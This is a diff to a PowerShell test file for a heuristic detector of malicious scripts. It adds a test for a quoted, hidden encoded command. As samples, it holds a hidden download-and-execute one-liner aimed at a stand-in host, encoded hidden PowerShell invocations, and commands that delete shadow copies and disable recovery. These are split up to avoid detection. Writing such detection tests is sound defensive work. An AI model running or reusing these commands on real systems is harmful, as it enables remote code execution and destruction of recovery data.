@@ -236,6 +236,7 @@ try{
 }finally{ Remove-Item -LiteralPath $tdx -Recurse -Force -ErrorAction SilentlyContinue }
 Assert-That ((Get-HeurThreat 'run.bat' $A.GetBytes($ps+' -nop -w hid'+'den -c "IE'+'X (New-Object Net.Web'+'Client).Download'+'String(''http://x.test/a'')"')) -eq 'Heuristic.Suspicious.Script') 'A hidden download-and-run one-liner is suspicious.'
 Assert-That ((Get-HeurThreat 'enc.cmd' $A.GetBytes($ps+' -NoProfile -WindowStyle Hid'+'den -e'+'nc '+('QQBCAEMA'*10))) -eq 'Heuristic.Suspicious.Script') 'A hidden encoded PowerShell command is suspicious.'
+Assert-That ((Get-HeurThreat 'encq.cmd' $A.GetBytes($ps+' -NoP -W Hid'+'den -E'+'nc "'+('QQBCAEMA'*10)+'"')) -eq 'Heuristic.Suspicious.Script') 'A hidden encoded command in quotes is suspicious too (5.28.8).'
 Assert-That ((Get-HeurThreat 'wipe.bat' $A.GetBytes('vss'+'admin dele'+'te shad'+'ows /all /quiet'+"`r`n"+'bcd'+'edit /set {default} recovery'+'enabled no')) -eq 'Heuristic.Suspicious.Script') 'Deleting shadow copies and recovery is suspicious.'
 Assert-That ((Get-HeurThreat 'install.ps1' $A.GetBytes('irm https://get.scoop.sh | i'+'ex')) -eq '') 'A well-known installer one-liner alone is not suspicious.'
 Assert-That ((Get-HeurThreat 'admin.ps1' $A.GetBytes("Invoke-WebRequest -Uri `$u -OutFile `$f`r`nStart-Process `$f -Wait")) -eq '') 'Downloading on one line and starting on another is not suspicious.'
